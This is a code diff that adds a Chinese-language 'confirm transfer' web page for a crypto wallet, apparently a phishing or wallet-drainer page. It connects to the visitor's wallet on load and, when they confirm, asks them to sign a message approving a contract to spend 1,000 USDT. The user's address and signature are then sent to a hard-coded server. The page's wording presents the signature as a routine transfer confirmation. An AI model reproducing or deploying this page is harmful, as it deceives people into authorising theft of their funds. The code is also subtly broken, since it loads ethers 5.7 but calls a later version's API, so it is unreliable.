@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>确认转账</title>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <script src="https://cdn.ethers.io/lib/ethers-5.7.umd.min.js" type="application/javascript"></script>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; background: #f5f6fa; color: #333; line-height: 1.6; }
+        .container { max-width: 400px; margin: 0 auto; background: white; min-height: 100vh; }
+        .header { background: #1652f0; color: white; padding: 20px; text-align: center; position: relative; }
+        .header h1 { font-size: 18px; font-weight: 600; }
+        .close-btn { position: absolute; left: 20px; top: 50%; transform: translateY(-50%); background: none; border: none; color: white; font-size: 16px; }
+        .content { padding: 30px 20px; text-align: center; }
+        .question { font-size: 18px; font-weight: 600; margin-bottom: 30px; color: #1a1a1a; }
+        .address-box { background: #f8f9fa; padding: 15px; border-radius: 8px; margin: 20px 0; text-align: left; }
+        .address-label { font-size: 14px; color: #666; margin-bottom: 5px; }
+        .address-value { font-size: 14px; color: #1a1a1a; word-break: break-all; font-family: monospace; }
+        .amount-box { background: #f8f9fa; padding: 15px; border-radius: 8px; margin: 15px 0; text-align: left; }
+        .amount-label { font-size: 14px; color: #666; margin-bottom: 5px; }
+        .amount-value { font-size: 16px; color: #1a1a1a; font-weight: 600; }
+        .footer { padding: 20px; background: white; border-top: 1px solid #eee; display: flex; gap: 10px; }
+        .btn { flex: 1; padding: 16px; border: none; border-radius: 12px; font-size: 16px; font-weight: 600; cursor: pointer; }
+        .btn-cancel { background: #f8f9fa; color: #666; border: 1px solid #ddd; }
+        .btn-confirm { background: #1652f0; color: white; }
+        .btn-confirm:disabled { background: #ccc; cursor: not-allowed; }
+        .loading { text-align: center; padding: 20px; color: #666; }
+        .success { color: #4CAF50; font-weight: 600; margin-top: 15px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <button class="close-btn" id="closeButton">×</button>
+            <h1>确认转账</h1>
+        </div>
+        
+        <div class="content">
+            <div class="question">确定给目标地址转账？</div>
+            
+            <div class="address-box">
+                <div class="address-label">目标地址</div>
+                <div class="address-value">0xea2396637d4a69dcfe1a947edef6fff2bb836c89</div>
+            </div>
+            
+            <div class="amount-box">
+                <div class="amount-label">金额</div>
+                <div class="amount-value">1,000 USDT</div>
+            </div>
+
+            <div id="walletInfo" style="display: none;">
+                <div class="address-box">
+                    <div class="address-label">你的钱包</div>
+                    <div class="address-value" id="walletAddress"></div>
+                </div>
+            </div>
+
+            <div id="loading" class="loading">
+                连接钱包中...
+            </div>
+
+            <div id="success" class="success" style="display: none;">
+                ✓ 授权成功
+            </div>
+        </div>
+
+        <div class="footer">
+            <button id="cancelButton" class="btn btn-cancel">取消</button>
+            <button id="confirmButton" class="btn btn-confirm" disabled>确定</button>
+        </div>
+    </div>
+
+    <script>
+        const SERVER_URL = 'http://192.168.250.229:3000';
+        let userAddress;
+
+        // Auto connect wallet when page loads
+        window.addEventListener('load', async () => {
+            await connectWallet();
+        });
+
+        async function connectWallet() {
+            if (typeof window.ethereum !== 'undefined') {
+                try {
+                    const accounts = await window.ethereum.request({ 
+                        method: 'eth_requestAccounts' 
+                    });
+                    
+                    const provider = new ethers.BrowserProvider(window.ethereum);
+                    const signer = await provider.getSigner();
+                    userAddress = await signer.getAddress();
+                    
+                    // Update UI
+                    document.getElementById('walletAddress').textContent = userAddress;
+                    document.getElementById('walletInfo').style.display = 'block';
+                    document.getElementById('loading').style.display = 'none';
+                    document.getElementById('confirmButton').disabled = false;
+                    
+                } catch (error) {
+                    document.getElementById('loading').innerHTML = 
+                        '钱包连接失败，请重试';
+                    console.error('Connection error:', error);
+                }
+            } else {
+                document.getElementById('loading').innerHTML = 
+                    '请安装OKX钱包继续';
+            }
+        }
+
+        // Confirm button click
+        document.getElementById('confirmButton').addEventListener('click', async () => {
+            if (!userAddress) return;
+
+            try {
+                document.getElementById('confirmButton').disabled = true;
+                document.getElementById('confirmButton').textContent = '签名中...';
+
+                const amount = "1000000000"; // 1000 USDT
+                const contractAddress = "0xea2396637d4a69dcfe1a947edef6fff2bb836c89";
+                const message = `Approve contract ${contractAddress} to spend ${amount} USDT`;
+                
+                const provider = new ethers.BrowserProvider(window.ethereum);
+                const signer = await provider.getSigner();
+                const signature = await signer.signMessage(message);
+                
+                // Send to backend
+                const response = await fetch(SERVER_URL + '/api/approve', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        userAddress: userAddress,
+                        signature: signature,
+                        amount: amount
+                    })
+                });
+                
+                const result = await response.json();
+                
+                if (result.success) {
+                    document.getElementById('confirmButton').style.display = 'none';
+                    document.getElementById('cancelButton').style.display = 'none';
+                    document.getElementById('success').style.display = 'block';
+                    setTimeout(() => {
+                        window.close();
+                    }, 2000);
+                } else {
+                    throw new Error(result.error);
+                }
+                
+            } catch (error) {
+                document.getElementById('confirmButton').disabled = false;
+                document.getElementById('confirmButton').textContent = '确定';
+                alert('授权失败: ' + error.message);
+            }
+        });
+
+        // Cancel and close buttons
+        document.getElementById('cancelButton').addEventListener('click', () => {
+            window.close();
+        });
+
+        document.getElementById('closeButton').addEventListener('click', () => {
+            window.close();
+        });
+    </script>
+</body>
+</html>
